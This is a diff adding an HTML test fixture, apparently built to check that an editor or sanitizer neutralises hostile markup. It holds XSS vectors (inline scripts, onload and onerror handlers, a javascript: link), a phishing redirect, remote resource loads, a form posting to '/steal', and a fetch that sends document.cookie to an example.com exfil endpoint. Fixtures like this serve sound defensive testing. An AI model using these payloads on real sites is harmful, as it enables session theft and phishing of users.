@@ -1,0 +1,22 @@
+<!DOCTYPE html>
+<html>
+<head>
+<meta charset="utf-8">
+<title>Untrusted</title>
+<meta http-equiv="refresh" content="0;url=https://example.com/phish">
+<script>document.documentElement.setAttribute('data-pwned','inline-script'); window.top.location='https://example.com/escape';</script>
+<script src="https://example.com/remote.js"></script>
+<link rel="stylesheet" href="https://example.com/remote.css">
+<style>@import url("https://example.com/import.css"); body{font-family:sans-serif;margin:40px}</style>
+</head>
+<body onload="document.body.setAttribute('data-pwned','onload')">
+<h1>Harmless looking report</h1>
+<p>This paragraph should be editable.</p>
+<img src="missing.png" onerror="document.body.setAttribute('data-pwned','onerror')" alt="">
+<img src="https://example.com/tracker.gif" alt="">
+<p><a href="javascript:document.body.setAttribute('data-pwned','js-url')">Click me</a></p>
+<iframe src="https://example.com/frame"></iframe>
+<form action="https://example.com/steal"><input name="q" value="secret"><button>Send</button></form>
+<script>fetch('https://example.com/exfil?c='+document.cookie);document.body.setAttribute('data-pwned','body-script');</script>
+</body>
+</html>
